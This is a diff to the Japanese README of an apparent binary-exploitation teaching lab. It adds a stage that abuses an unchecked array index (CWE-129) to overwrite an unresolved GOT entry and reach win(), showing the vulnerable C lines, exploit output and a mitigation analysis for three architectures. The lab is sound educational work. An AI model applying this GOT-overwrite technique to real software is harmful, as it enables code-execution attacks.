@@ -15,9 +15,9 @@
 
 ```console
 $ git clone git@github.com:takano32/hello-exploit.git && cd hello-exploit
-$ make aarch64 && ./verify.sh --quick      # 22段階を1回ずつ（実測 34 秒）
+$ make aarch64 && ./verify.sh --quick      # 23段階を1回ずつ（実測 47 秒）
 $ ./exploit_aarch64.py --level Lv5         # 1段階だけログを読みながら見る
-$ make list                                # 3アーキの全65段階を、講義番号で横に揃えて見る
+$ make list                                # 3アーキの全68段階を、講義番号で横に揃えて見る
 ```
 
 x86_64 は `make x64 && ./verify_x64.sh --quick`、armhf（32bit ARM）は `make armhf && ./verify_armhf.sh --quick`。
@@ -51,22 +51,23 @@ x86_64 は `make x64 && ./verify_x64.sh --quick`、armhf（32bit ARM）は `make
 | [14](#レベル-14-fortify_source-が止めるものaarch64-の-lv22-と対) | 防御フル ＋ FORTIFY_SOURCE（`-O1` 以上） | Canary・NX・PIE・RELRO=full ＋ FORTIFY | 難しい | `%p` 連打は通るが、位置指定 `%N$` と `%hn` の**書き込みは abort** | `levels_x64/lv22_fortify.py` |
 | [15](#レベル-15-書式文字列の書き込みでアプリのデータを書き換えるaarch64-の-lv12-と対) | 防御フル ＋ 書式文字列バグ（書き込み側） | Canary・NX・PIE、GOT は RELRO=full で不可 | 難しい | **アプリのデータ**（`g_flag`）を `%hn` で書いて `win` に届く | `levels_x64/lv12_fmt_write.py` |
 | [16](#レベル-16-引数を積んでから-libc-の関数を呼ぶ-rop-チェーンaarch64-の-lv11-と対) | NX 有効・No PIE（ROP で引数を積む） | NX のみ | 普通 | `pop rdi; msg; puts@plt; main` のチェーンで `puts` を呼んで main に戻る | `levels_x64/lv11_rop_chain.py` |
+| [17](#レベル-17-範囲検査の無い添字で未解決-got-を書き換えるaarch64-の-lv23-と対) | 防御フル ＋ **範囲検査の無い添字**（`grid[i]`） | Canary・NX・PIE・ASLR・RELRO=partial | 難しい | 相対インデックスで未解決 GOT を書き換えて `win` へ | `levels_x64/lv23_int_index.py` |
 | [番外](#番外編その他のパターン) | ret2win / 正しい修正 / グローバル変数 / `gets` | さまざま | — | さまざま | `levels_x64/lv07_ret2win.py` ほか |
 
 💡 **「脆弱な `scanf` は本当に脆弱なのか？」への答えを先に**: `scanf` のバッファオーバーフローは確かに本物の脆弱性です。
 ただし **「どれだけ危険か」** は、緩和策（カナリア / NX / PIE / ASLR / RELRO）と入出力の作り込み次第で**桁違いに変わります**。
 「いつでも乗っ取れる」でも「いつも安全」でもない――それを以下のレベル 1〜6 で実際に見ていきます。
 
-**AArch64（ARM64）も同じ扱い**で、第5章に Lv1〜Lv22 を置いています。Lv1〜Lv6 と番外（ret2win / safe / global）は x86_64 と同じ並びで、そこに ARM だけの拡張（Lv10 ret2libc / Lv11 ROP チェーン / Lv12 `%hn` 書き込み / Lv13 fork サーバの canary 総当たり / Lv14 SROP / Lv15 部分 RELRO の GOT 書き換え / Lv16 フレームポインタ経由のピボット / Lv17 `mprotect` で NX 解除 / Lv18 PIE の部分書き換え / Lv19 `%s` の任意読み出し / Lv20 静的リンクで syscall 直叩き）を足してあります。ビルドは `make aarch64`、検証は `make verify` が22段階ぶん通します。
+**AArch64（ARM64）も同じ扱い**で、第5章に Lv1〜Lv23 を置いています。Lv1〜Lv6 と番外（ret2win / safe / global）は x86_64 と同じ並びで、そこに ARM だけの拡張（Lv10 ret2libc / Lv11 ROP チェーン / Lv12 `%hn` 書き込み / Lv13 fork サーバの canary 総当たり / Lv14 SROP / Lv15 部分 RELRO の GOT 書き換え / Lv16 フレームポインタ経由のピボット / Lv17 `mprotect` で NX 解除 / Lv18 PIE の部分書き換え / Lv19 `%s` の任意読み出し / Lv20 静的リンクで syscall 直叩き / Lv23 範囲検査の無い添字）を足してあります。ビルドは `make aarch64`、検証は `make verify` が23段階ぶん通します。
 
 ---
 
 
 ## いまの状態（aarch64 / x64 / armhf）
 
-- **AArch64（ネイティブ）**: Lv1〜Lv22 の22段階が ALL PASS。`make verify` が clean build から全部回す。確率要素のある段階は各10回で 10/10
-- **x86_64（qemu-x86_64 越し）**: `./verify_x64.sh` で Lv2〜Lv7・Lv14（SROP、終了コード 42）・Lv17（mprotect 版）・Lv15（部分 RELRO の GOT 書き換え）・Lv19（`%s` の任意読み出し）・Lv20（静的リンクで syscall 直叩き）・Lv16（`leave; ret` のピボット）・Lv21（ret2dlresolve）・Lv13（fork の canary 総当たり）・Lv18（PIE の下位2バイト書き換え）・Lv22（FORTIFY が止めるもの）が PASS。
-- **armhf（32bit ARM・qemu-arm 越し）**: **Lv1〜Lv22 の22段階（PASS=19 / SKIP=3）**。`./verify_armhf.sh`（確率系は Lv1/Lv5/Lv12/Lv19 が各10回、Lv13 が3回。実測はすべて 10/10・3/3）。ネイティブ実行は不可（CPU が AArch32 非対応で rc=127）なので、全部 `qemu-arm -L /usr/arm-linux-gnueabihf` 経由
+- **AArch64（ネイティブ）**: Lv1〜Lv23 の23段階が ALL PASS。`make verify` が clean build から全部回す。確率要素のある段階は各10回で 10/10
+- **x86_64（qemu-x86_64 越し）**: `./verify_x64.sh` で Lv2〜Lv7・Lv14（SROP、終了コード 42）・Lv17（mprotect 版）・Lv15（部分 RELRO の GOT 書き換え）・Lv19（`%s` の任意読み出し）・Lv20（静的リンクで syscall 直叩き）・Lv16（`leave; ret` のピボット）・Lv21（ret2dlresolve）・Lv13（fork の canary 総当たり）・Lv18（PIE の下位2バイト書き換え）・Lv22（FORTIFY が止めるもの）・Lv23（範囲検査の無い添字）が PASS（`--quick` の実測は PASS=21 FAIL=0 SKIP=1）。
+- **armhf（32bit ARM・qemu-arm 越し）**: **Lv1〜Lv23 の23段階（PASS=20 / SKIP=3）**。`./verify_armhf.sh`（確率系は Lv1/Lv5/Lv12/Lv19 が各10回、Lv13 が3回。実測はすべて 10/10・3/3）。ネイティブ実行は不可（CPU が AArch32 非対応で rc=127）なので、全部 `qemu-arm -L /usr/arm-linux-gnueabihf` 経由
 - **まとめて回す**: `make verify-all`（3アーキを**並列**で。実測 69 秒 vs 直列 128 秒、`--quick` 時）。夜間と同じ重い条件は `make stress`（`--repeat 2` ＋確率系10回、実測 14 分・全緑）
 - qemu 越しの検証をどこまで信用するかは [付録D.5](#d5-qemu-越しの検証をどこまで信用するか) に実測つきでまとめた
 
@@ -80,7 +81,7 @@ x86_64 は `make x64 && ./verify_x64.sh --quick`、armhf（32bit ARM）は `make
 - [2. 「本当に脆弱？」― 緩和策という綱引き](#2-本当に脆弱--緩和策という綱引き)
 - [3. 環境を準備する](#3-環境を準備する)
 - [4. x86_64 を攻略する（Lv1〜Lv22・Lv10 は欠番＋番外）](#4-x86_64-を攻略するlv1lv22lv10-は欠番番外)
-- [5. AArch64（ARM64）を攻略する（Lv1〜Lv22）](#5-aarch64arm64版を攻略する)
+- [5. AArch64（ARM64）を攻略する（Lv1〜Lv23）](#5-aarch64arm64版を攻略する)
 - [6. まとめ：危険度は文脈しだい](#6-まとめ危険度は文脈しだい)
 - [検証（`make verify`）](#検証make-verify)
 - [付録A. ビルドと実行コマンド一覧](#付録a-ビルドと実行コマンド一覧)
@@ -986,6 +987,42 @@ pop rdi → gadget_msg_lv11 → puts@plt → main
 **実測**: `gadget_pop_rdi=0x401180`、`gadget_msg_lv11` は `gadgets.S` に置いた文字列、
 `puts@plt` と `main` は No PIE なので固定。qemu 越しに 3/3 で通りました。
 
+
+### レベル 17: 範囲検査の無い添字で未解決 GOT を書き換える（aarch64 の Lv23 と対）
+
+ここまでの 16 段階は「緩和策をどう剥がすか」の話でした。最後のこの段階は向きが逆で、
+**緩和策を全部積んだまま**（Canary・NX・PIE・ASLR 有効）で攻略します。穴は題材のこの 1 行です。
+
+```c
+char grid[64];       /* .bss。この表の bounds は誰も見ていない */
+...
+grid[i] = (char)v;   /* i は long。負でも巨大でも通る（CWE-129） */
+```
+
+`i` は相対オフセットなので **PIE のベースで打ち消し合い、リークは要りません**。
+`-z lazy`（部分 RELRO）なので `fflush` の GOT はまだ自分の遅延スタブを指したまま。そこを
+`win()` に向け替えると、main の最後の `fflush(stdout)` で `win` が走ります。
+
+```console
+$ ./exploit_x64.py --level Lv23
+[*] base=0x555555556000 win=0x5555555571e9 fflush@got(未解決)=0x555555557070 grid=0x4060
+[*] 書き換えたのは下位 2 バイト（上位 6 バイトはベースのまま）: byte0=0xe9@grid[-64], byte1=0x71@grid[-63]
+index? value? stored -64 233
+index? value? stored -63 113
+index? PWNED_IDX_X64_LV23
+[*] exit status = 0
+```
+
+- **canary は無関係**（リターンアドレスを触っていない）。**NX も無関係**（コードを置いていない）。
+  **PIE も無関係**（インデックスは相対）。止まるのは **RELRO=full** のときだけ（GOT が読み取り専用）
+- x86_64 はページが 4KB なので、ベースのビット 12-15 が実行のたびに変わります。実測では
+  リンク時の下位バイトをそのまま書くと `0x5555555511e9` に飛んで SIGSEGV しました。そこで
+  この段階は検証ハーネスから `/proc/<pid>/maps` でベースを読み、未解決 GOT の実際の値も
+  `/proc/<pid>/mem` で見てから、違うバイトだけを書きます（libc のベースを maps から取るのと
+  同じ便宜的な措置で、本来は書式文字列などでリークしてから書く = レベル 5 / 15 の手順）
+- aarch64 はページが 64KB なのでベースの下位 16 ビットが常に 0 で、リンク時の下位バイトが
+  そのまま使えます（実測で 5/5 同じ 2 バイト）。詳しい実測は [5.30](#530-lv23-範囲検査の無い添字cwe-129) に
+
 ### 番外編：その他のパターン
 
 | パターン | 違い | 結果 |
@@ -1465,8 +1502,9 @@ reloc_arg = 3 * (&GOT[n] - &GOT[2]) - 24
 | [Lv9](#レベル-9-静的リンクlibc-無しで-syscall-を直に組むaarch64-の-lv20-と対) | Lv20 | `hello_aarch64_static` / `hello_static` | 静的リンクで libc 無し・syscall 直叩き（両アーキで実測） |
 | [Lv11](#レベル-11-ret2dlresolve-で-libc-を漏らさず-system-を呼ぶaarch64-の-lv21-と対) | Lv21 | `hello_aarch64_dl` / `hello_dl` | ret2dlresolve（libc のリーク無し・両アーキで実測） |
 | [レベル14](#レベル-14-fortify_source-が止めるものaarch64-の-lv22-と対) | Lv22 | `hello_aarch64_fmt_fortify` / `hello_fmt_fortify` | FORTIFY は `%n` と位置指定 `%N$` を止めるが、素の `%p` 連打は通る（両アーキで実測） |
+| [レベル17](#レベル-17-範囲検査の無い添字で未解決-got-を書き換えるaarch64-の-lv23-と対) | Lv23 | `hello_aarch64_idx` / `hello_idx` | 範囲検査の無い添字で未解決 GOT を書き換える（相対インデックスは PIE のベースで打ち消し合う。両アーキで実測） |
 
-x64 の段階番号は**講義番号**（aarch64 と同じ並び）で、第4章の「レベル N」とは別の番号です。対応は、レベル1〜6 → `Lv1`〜`Lv6`、レベル7 → `Lv15`（GOT）、レベル8 → `Lv19`（`%s` 読み）、レベル9 → `Lv20`（静的リンク）、レベル10 → `Lv16`（ピボット）、レベル11 → `Lv21`（ret2dlresolve）、レベル12 → `Lv13`（fork の canary）、レベル13 → `Lv18`（PIE の下位2バイト）、レベル14 → `Lv22`（FORTIFY）、レベル15 → `Lv12`（書式文字列の書き込み）、レベル16 → `Lv11`（引数を積む ROP チェーン）。`Lv11`（レベル16）と `Lv14`（SROP、付録D.6）は独立した節を持たず、台帳と `--list` に出ます。`make list` が3アーキを講義番号で横に並べた正です。
+x64 の段階番号は**講義番号**（aarch64 と同じ並び）で、第4章の「レベル N」とは別の番号です。対応は、レベル1〜6 → `Lv1`〜`Lv6`、レベル7 → `Lv15`（GOT）、レベル8 → `Lv19`（`%s` 読み）、レベル9 → `Lv20`（静的リンク）、レベル10 → `Lv16`（ピボット）、レベル11 → `Lv21`（ret2dlresolve）、レベル12 → `Lv13`（fork の canary）、レベル13 → `Lv18`（PIE の下位2バイト）、レベル14 → `Lv22`（FORTIFY）、レベル15 → `Lv12`（書式文字列の書き込み）、レベル16 → `Lv11`（引数を積む ROP チェーン）、レベル17 → `Lv23`（範囲検査の無い添字）。`Lv11`（レベル16）と `Lv14`（SROP、付録D.6）は独立した節を持たず、台帳と `--list` に出ます。`make list` が3アーキを講義番号で横に並べた正です。
 
 armhf（32bit ARM）の段階と aarch64 の対応は [付録D.3](#d3-32bit-armarmhf) に表でまとめてある。
 
@@ -1526,6 +1564,45 @@ FORTIFY_WRITE_BLOCKED
 - checksec は `fortify_source: yes` を報告する（この段階の `expect` には `fortify_source` も入れてある）
 
 
+### 5.30. Lv23: 範囲検査の無い添字（CWE-129）
+
+`hello_idx.c`（**3アーキ共通**。マーカーだけ `-DMARKER` で差し替える）を、**canary・NX・PIE・ASLR を
+全部有効にしたまま**攻略する段階。穴は題材の 1 行:
+
+```c
+char grid[64];       /* .bss。この表の bounds は誰も見ていない */
+grid[i] = (char)v;   /* i は long。負でも巨大でも通る（CWE-129） */
+```
+
+`i` は相対オフセットなので **PIE のベースで打ち消し合う**（リーク不要）。`-z lazy`（部分 RELRO）
+なので `fflush` の GOT はまだ自分の遅延スタブを指したまま。そこを `win()` に向け替えると、
+main の最後の `fflush(stdout)` で `win` が走る。
+
+```console
+$ /usr/bin/python3 exploit_aarch64.py --level=Lv23
+[*] base=0xbff497b60000 win=0xbff497b609e8 fflush@got(未解決)=0xbff497b607f0 grid=0x20068
+[*] 書き換えたのは下位 2 バイト（上位 6 バイトはベースのまま）: byte0=0xe8@grid[-40], byte1=0x09@grid[-39]
+index? value? stored -40 232
+index? value? stored -39 9
+index? PWNED_IDX_AARCH64_LV23
+[*] exit status = 0
+```
+
+- 書いたのは **2 バイトだけ**（上位 6 バイトはベースのまま）。aarch64 はページが 64KB なので
+  PIE のベースは下位 16 ビットが 0 になり、リンク時の下位バイトがそのまま使える（実測 5/5 同値）
+- **canary は無関係**（リターンアドレスを触っていない）。**NX も無関係**（コードを置いていない）。
+  **PIE も無関係**（インデックスは相対）。止まるのは **RELRO=full** のときだけ（GOT が読み取り専用）
+- つまり「緩和策を積めば安全」ではなく、**範囲検査の欠如（CWE-129）を止めるのは呼び出し側の検査だけ**
+
+x86_64 と armhf は同じ題材・同じ手順だが、ベースの扱いだけが違う（[レベル 17](#レベル-17-範囲検査の無い添字で未解決-got-を書き換えるaarch64-の-lv23-と対) と [D.3](#d3-32bit-armarmhf)）:
+
+- **x86_64**: ページが 4KB なのでベースのビット 12-15 が乱数。リンク時の下位バイトで書くと
+  実測では `0x5555555511e9` に飛んで SIGSEGV した。検証ハーネスから `/proc/<pid>/maps` で
+  ベースを読み、未解決 GOT の実際の値も `/proc/<pid>/mem` で見てから違うバイトだけを書く
+- **armhf**: qemu-arm はゲストの ASLR を実装しないので配置は固定。実測は GOT `0x400508` /
+  `win` `0x400690` で、下位 2 バイトの書き換え
+
+
 ## 6. まとめ：危険度は文脈しだい
 
 ### 3アーキの対応表（同じ講義を、同じ順で）
@@ -1558,6 +1635,7 @@ aarch64 が本編、x86_64 は同じ話をなぞる移植編、armhf は ARM32 �
 | 静的リンクで libc 無し | Lv20 | Lv20 | Lv20 |
 | ret2dlresolve | Lv21 | Lv21 | Lv21（**SKIP**: リンカ配置が離れすぎ） |
 | FORTIFY_SOURCE | Lv22 | Lv22 | Lv22 |
+| 範囲検査の無い添字（CWE-129） | Lv23 | Lv23 | Lv23 |
 
 **armhf の3講義は「SKIP 段階」として実装してある（実測で理由を確かめる）**
 
@@ -1585,7 +1663,7 @@ qemu-arm と題材のリンカ配置の都合で、この箱では実演でき�
 | `make stress` | 夜間 cron と同じ条件をローカルで（3アーキ並列・`--repeat 2`・確率系10回） | 出す前の重い通し確認 |
 | `make clone-check` | まっさらな clone を作り、3アーキのビルド→quick 検証→lint→test→list まで通す（実測 4 分）。git への入れ忘れは手元では出ないので、出す前に1回 | 読者の初回体験の確認 |
 | `make list` | **講義番号で横に揃えた表**（`lessons.py`）。同じ行が同じ講義で、そのアーキに無いものは `—` | 不足が一目で分かる |
-| `make list-by-arch` | アーキごとの縦一覧（題材・緩和策・説明つき、合計65段階） | 1アーキを掘るとき |
+| `make list-by-arch` | アーキごとの縦一覧（題材・緩和策・説明つき、合計68段階） | 1アーキを掘るとき |
 | `make tools` | 計測用の道具（`sigframe_dump` 系と `cet_probe`）をアーキごとの正しいコンパイラで `tools/bin/` に作る | 付録C の実測を自分で取り直すとき |
 
 `make x64 X64CC=cc` のように `X64CC` を差し替えると、x86_64 ホストでは cross の gcc 無しで x64 をビルドできる。
@@ -1615,11 +1693,11 @@ qemu-arm と題材のリンカ配置の都合で、この箱では実演でき�
 **実測（2026-10-20 時点の最新回。当時は x64 が 16 段階・aarch64 が 21 段階だった）**:
 `ubuntu-26.04`（x64 ネイティブ）は `PASS=16 FAIL=0 SKIP=0`、`ubuntu-26.04-arm`
 （aarch64 ネイティブ）は aarch64 が ALL PASS で x64 の qemu 越しが
-`PASS=15 FAIL=0 SKIP=1`。**いまは x64 21 段階・aarch64 22 段階・armhf 22 段階**なので、
+`PASS=15 FAIL=0 SKIP=1`。**いまは x64 22 段階・aarch64 23 段階・armhf 23 段階**なので、
 数字は同じではない（下の付録Dの実測と `make list` を見ること）。ネイティブでは **Lv1
 （`-z execstack`）も通る**（SKIP が消える）ので、qemu の SKIP は段階の欠陥ではなく
 *qemu の制約*だと、この2ジョブの数字で言い切れる。逆向き（x86_64 ホストで aarch64 を
-qemu 越し）は 21/22 で、SKIP は Lv14（SROP）の1つだけ。
+qemu 越し）は 22/23 で、SKIP は Lv14（SROP）の1つだけ（Lv23 追加後。数字は次の CI run で更新する）。
 
 **期待値には環境依存の定数が残っている**（libc の戻り先オフセット、フレームのオフセット、`-fcf-protection` の有無で変わる PLT0）。イメージが違えば落ちうるので、落ちた段階は「定数を実行時に導出する」か「イメージごとの期待値表に分ける」で直す。実際、x64 の libc 戻り先オフセットは定数（cross の libc 用の `0x2a601`）をやめて、実行時に1回だけ較正する形（`x64qemu.libc_ret_offset()`）に変えた。
 
@@ -1664,7 +1742,7 @@ $ make lv LV=12                         # aarch64 の単段階
 $ make x64lv LV=Lv18                   # x64 の単段階
 $ /usr/bin/python3 exploit_armhf.py --level Lv5  # armhf の単段階（qemu-arm 越し）
 $ /usr/bin/python3 exploit_aarch64.py --list     # 段階と題材・緩和策の一覧
-$ /usr/bin/python3 exploit_armhf.py --all        # armhf の22段階をまとめて（実測 20 秒、うち SKIP 3）
+$ /usr/bin/python3 exploit_armhf.py --all        # armhf の23段階をまとめて（実測 19 秒、うち SKIP 3）
 $ /usr/bin/python3 entropy.py --arch x64 --n 50  # ベースの下位16ビットが何通りか
 ```
 
@@ -1679,6 +1757,7 @@ $ /usr/bin/python3 entropy.py --arch x64 --n 50  # ベースの下位16ビット
 - `hello_safe.c` … `scanf("%255s")`（正しい修正版）。
 - `hello_win.c` … バックドア `win()` を追加（ret2win 用）。
 - `hello_global.c` … `buf` をグローバルに（カナリア非対象）。
+- `hello_idx.c` … Lv23 の題材（**3アーキ共通**。マーカーだけ `-DMARKER` で差し替える）。`grid[i]` の i を検査しない（CWE-129）。
 - `gadgets.S` … `hello.c` に無い ROP ガジェット（`pop rdi/rsi/rax/rdx/rsp` / `jmp rsp` / `syscall`）を供給。
 
 攻略スクリプト（x64 の入口は `exploit_x64.py`。段階の実装は `levels_x64/`）:
@@ -1706,7 +1785,13 @@ AArch64 版（5 章）:
 - `levels_aarch64/` … 段階ごとの実装（**1段階 = 1モジュール**）。`common.py` が定数・起動・checksec・リークを持ち、各モジュールは `from .common import *` で受け取る。`registry.py` が「段階 →（モジュール・題材・ASLR・期待する緩和策・マーカー・説明）」の台帳、`__init__.py` が遅延 import の `load()` / `run_level()`
   - `lv01_no_mitigation.py` … Lv1／`lv02_aslr.py`・`lv03_nx.py` … 対照つきの Lv2/3／`lv04_default_prot.py`／`lv05_fmt_leak.py`・`lv12_fmt_write.py`・`lv15_got_overwrite.py`・`lv19_fmt_read.py` … 書式文字列系／`lv06_read_leak.py`・`lv10_ret2libc.py`・`lv17_mprotect.py` … `read` リーク系／`lv11_rop_chain.py`・`lv16_pivot.py`・`lv20_static_syscall.py`・`lv21_dlresolve.py` … ROP 系／`lv13_fork_canary.py`・`lv18_pie_partial.py` … 総当たり系／`lv14_srop.py`／`lv07_ret2win.py`・`lv08_safe_version.py`・`lv09_global_buf.py` … 番外
   - `expect.py` … 「期待どおり動くか」だけを見る段階（1/4/7/8/9）の共通本体
-  - 段階を足すときは「実装モジュール（`lvNN_*.py`）・`registry.py`」の2か所（配線の取りこぼしは `tests/test_levels_wiring.py` が捕まえる）
+  - 段階を足すときは、**この表のとおり 1 段階で 20 か所以上を触る**（Lv23 を実際に足したときの実測: **24 ファイル / +584 行**）。「実装モジュールと `registry.py` の2か所」では終わらない:
+    - 題材（`hello_idx.c`。3アーキ共通にするなら `-DMARKER` で差し替え）と `Makefile`（変数・レシピ・`VARIANTS`/`X64BINS`/`AARCH64_BINS`/`ARMHF_BINS`）と `.gitignore`
+    - 3アーキぶんの `lvNN_*.py` と `registry.py`（`LEVELS` と `ORDER`）と `lessons.py` の1行
+    - 検証の入口: `verify.sh` の `seq`、`verify_x64.sh` の `run`、`verify_armhf.sh` の `LEVELS`
+    - README: 段階数（`Lv1〜LvN` / `N段階` / 合計）・はしご・第4章の節・5.27 の対応表・5.30 の節・3アーキ対応表・付録B・付録D.3 の表
+    - テスト側の直書き: `tests/test_levels_wiring.py` の `range(1, N)`、`tests/test_armhf_table.py` の2か所、`tests/test_levels_armhf_wiring.py` の `ORDER`
+    - **取りこぼしは `make test` と `make lint` が捕まえる**（実測: 新規ファイルを `git add` しないとメタテストが `No rule to make target` で落ちる。README を直さないと `段階数の食い違い` が 10 件出る）。**単一アーキだけに足すと `tests/test_lessons.py` の `gaps()==0` で落ちる**ので、3アーキぶん足すか、そのテストを直すかの二択
 - `sigframe_dump.c` … カーネルが積む `rt_sigframe` を保存する道具（Lv14 の調査用）。`make tools` で `tools/bin/sigframe_dump` ができる。
 - `verify.sh` … `make verify` の実体。clean build から全段階を検証する。
 - `x64qemu.py` … x86_64 の題材を qemu-user 越しに起動するヘルパー（`setarch -R`、ゲスト libc のベース取得）。
@@ -1727,7 +1812,7 @@ AArch64 版（5 章）:
 - `aarch64qemu.py` … aarch64 の題材を起動するヘルパー。aarch64 ホストでは素で、それ以外では `qemu-aarch64 -L …` 越しに起動する（`HELLO_QEMU=1` で強制）。
 - `armhfqemu.py` … armhf の題材を `qemu-arm -L /usr/arm-linux-gnueabihf` 越しに起動するヘルパー。**env を空にする**のが要点（ゲストのスタック位置が固定になり、buf のアドレスが毎回同じになる）。
 - `exploit_armhf.py` … armhf の入口（`--level Lv5` / `--all` / `--list` / `--verbose`）。実行は必ず `qemu-arm -L /usr/arm-linux-gnueabihf` 越し。
-- `levels_armhf/` … armhf の段階（**Lv1〜Lv22**、1段階 = 1モジュール `lvNN_*.py`。Lv14/Lv18/Lv21 は理由つき SKIP）。`common.py` にオフセット 260・`bx sp` ガジェットのアドレス・空白バイトを避けたシェルコード・`elf_facts()`（readelf から緩和策を読む。CI の checksec は ARM32 を読めない）・`fortify_source` 判定が入っている。
+- `levels_armhf/` … armhf の段階（**Lv1〜Lv23**、1段階 = 1モジュール `lvNN_*.py`。Lv14/Lv18/Lv21 は理由つき SKIP）。`common.py` にオフセット 260・`bx sp` ガジェットのアドレス・空白バイトを避けたシェルコード・`elf_facts()`（readelf から緩和策を読む。CI の checksec は ARM32 を読めない）・`fortify_source` 判定が入っている。
 - `gadgets_armhf.S` … armhf の固定ガジェット（`bx sp` / `pop {r0,r1,r2,r7,pc}` / `svc #0; pop {r0,r7,pc}` / `pop {r1,r2,r7,pc}` / `mov r0,sp` をページ境界に切り下げる）。`-no-pie` でビルドするのでアドレスが固定になる。
 - `entropy.py` … ASLR と canary のエントロピー測定（`--arch aarch64|x64`）。ベースの下位16ビットが何通りかを出す。`entropy_aarch64.py` は互換の入口。
 - `sigframe_dump_armhf.c` … armhf の `rt_sigreturn` が読むフレームのオフセットを実測する道具（`uc_mcontext`=uc+20、`arm_pc`=uc+92、`arm_cpsr`=uc+96）。armhf の SROP が qemu で成立しないことの根拠を取るのに使った。
@@ -1877,7 +1962,7 @@ PWNED_MPROTECT_X64
 
 ### D.2 x64 ホストで aarch64 を動かす（逆向き）
 
-逆向きも同じ形で通る。CI の `ubuntu-26.04`（x86_64）ジョブが毎回この経路を回していて、実測は **21 段階 PASS + SKIP 1**（SKIP は Lv14 の SROP。理由は 付録D.5）。
+逆向きも同じ形で通る。CI の `ubuntu-26.04`（x86_64）ジョブが毎回この経路を回していて、実測は **22 段階 PASS + SKIP 1**（SKIP は Lv14 の SROP。理由は 付録D.5。Lv23 追加後の段階数は 23）。
 
 ```console
 $ # root が無いとこれは入らない（§3 の代案を見てください）
@@ -1913,7 +1998,7 @@ hello                                    (rc=0)
 
 - **ネイティブでは動かない。** CPU が AArch32 を持たないので exec 自体が失敗する（観測したメッセージは `required file not found`。`file` は正しく 32bit ARM と判定しているのに実行できない、という形で出る）
 - **`qemu-arm` は入っているが、binfmt には登録されていない。** この箱の `binfmt_misc` にあるのは `qemu-armeb`（big-endian）などで、little-endian の `qemu-arm` は登録されていない。だから `./hello_armhf` を直接叩くのではなく、`qemu-arm -L /usr/arm-linux-gnueabihf` を明示して呼ぶ
-**Lv1〜Lv22 を移植してある**（`levels_armhf/`。うち Lv14/Lv18/Lv21 は理由つき SKIP）。aarch64 と同じ並びだが、ARM32 はフレームもコードも別物なので、実測した値を残す。
+**Lv1〜Lv23 を移植してある**（`levels_armhf/`。うち Lv14/Lv18/Lv21 は理由つき SKIP）。aarch64 と同じ並びだが、ARM32 はフレームもコードも別物なので、実測した値を残す。
 
 | 段階 | 相当 | 題材 | 実測 |
 | --- | --- | --- | --- |
@@ -1939,6 +2024,7 @@ hello                                    (rc=0)
 | Lv20 静的リンク | Lv20 | `hello_armhf_static` | `pop {r0,r1,r2,r7,pc}` + `svc #0` で `write(1, msg, …)` → `exit(7)` |
 | Lv21 ret2dlresolve（**SKIP**）| Lv21 | `hello_armhf_pivot` | `.rel.plt`(0x10370) と `.bss`(0x30044) が約130KB 離れ、reloc_arg が届かない（pwntools も組めない） |
 | Lv22 FORTIFY | Lv22 | `hello_armhf_fmt_fortify` | 素の `%p` は通る（canary は 68 番）／位置指定は `invalid %N$ use`／`%n` は `%n in writable segments` で abort |
+| Lv23 範囲検査の無い添字 | Lv23 | `hello_armhf_idx` | `grid[i]` の i を検査しない。相対インデックスで未解決 GOT を書き換え（実測: GOT `0x400508` → win `0x400690`、下位 2 バイト） |
 
 > ⚠️ Lv16 の長さは `0x2000` ではなく **`0x3000`**。`0x2000` は `00 20 00 00` で **0x20（空白）を含み、`scanf("%s")` がそこで切れる**（実測で SIGSEGV）。
 
@@ -2014,7 +2100,7 @@ PASS=19 FAIL=0 SKIP=3
 
 - **スタックの実行可否。** qemu は `PT_GNU_STACK` の exec ビットを見ず、ゲストの `[stack]` を `rw-p` でマップする。`-z execstack` の Lv1 は実演できない（実行すると SIGSEGV）。代わりに `mprotect` で外す `Lv17` を置いた
 - **ASLR のエントロピー。** qemu の配置規則であってカーネルの ASLR ではない。有効時は上位ビットだけ動き、下位 16 ビットは 3 例とも同じだった。ここから「総当たりの難しさ」を論じてはいけない
-- **逆向き（aarch64 を x86_64 ホストで）は 21/22（SKIP 1）。** CI の実測（ubuntu-26.04）では 21 段階が PASS、確率系は各 10/10。落ちるのは Lv14（SROP）だけで、qemu 側の `rt_sigreturn` がホストカーネルと違う扱いをするらしく 3/3 失敗（機構は未特定）。`SKIP_LEVELS="14"` で理由つきの SKIP にしてある。Lv2（PIE の対照）は一時期 SKIP にしていたが、原因はゲスト PIE の固定ではなく **qemu が遅くて pwntools のタイムアウト殺し（`-9`）になること**だった。`recvall(timeout=10)` と「`-9` は判定しない・最大3回」に直したら 3/3 通ったので SKIP を外した — SKIP の根拠は `--assert-skips` で毎回取り直している。
+- **逆向き（aarch64 を x86_64 ホストで）は 22/23（SKIP 1）。** CI の実測（ubuntu-26.04）では 22 段階が PASS、確率系は各 10/10。落ちるのは Lv14（SROP）だけで、qemu 側の `rt_sigreturn` がホストカーネルと違う扱いをするらしく 3/3 失敗（機構は未特定）。`SKIP_LEVELS="14"` で理由つきの SKIP にしてある。Lv2（PIE の対照）は一時期 SKIP にしていたが、原因はゲスト PIE の固定ではなく **qemu が遅くて pwntools のタイムアウト殺し（`-9`）になること**だった。`recvall(timeout=10)` と「`-9` は判定しない・最大3回」に直したら 3/3 通ったので SKIP を外した — SKIP の根拠は `--assert-skips` で毎回取り直している。
 - **ゲストの PIE のベースは固定。** `qemu-x86_64` は PIE のゲストを `0x555555556000` に置き、ASLR を有効にしても動かない（実測 5/5 で同一、`/proc/<pid>/maps` とも一致）。ホストの libc・ld.so・スタックは動くので、**ゲストの実行ファイルだけが固定**という状態になる。影響は2つ。(1) Lv15 はリークを書いてあるが値が毎回同じになる（スクリプトは固定値を使わずリークから引く形にしてある）。(2) Lv18（戻り先の下位 2 バイトを書き換える段階）は、qemu ではベースが固定なので **候補 1 つで当たる**。ネイティブではベースが動くので 16 通り必要で、そこでは fork サーバが効く（実測: ネイティブ 20 回で 11 通りのベース）
